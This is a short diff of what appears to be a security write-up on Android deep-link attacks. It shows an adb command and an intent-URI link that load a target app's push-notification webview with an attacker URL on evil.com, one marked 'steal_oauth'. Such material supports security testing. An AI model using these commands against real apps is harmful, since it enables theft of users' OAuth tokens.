@@ -178,7 +178,7 @@ adb shell am start -a android.intent.action.VIEW \
   -d "target-app://push_notification_webview?url=https://evil.com/steal_oauth"
 
 # Craft intent URI for web-based exploit
-<a href="intent://push_notification_webview?url=https://evil.com#Intent;scheme=target-app;package=com.target.app;end">Click</a>
+echo '<a href="intent://push_notification_webview?url=https://evil.com#Intent;scheme=target-app;package=com.target.app;end">Click</a>'
 ```
 
 ### Token Endpoint Auth Bypass
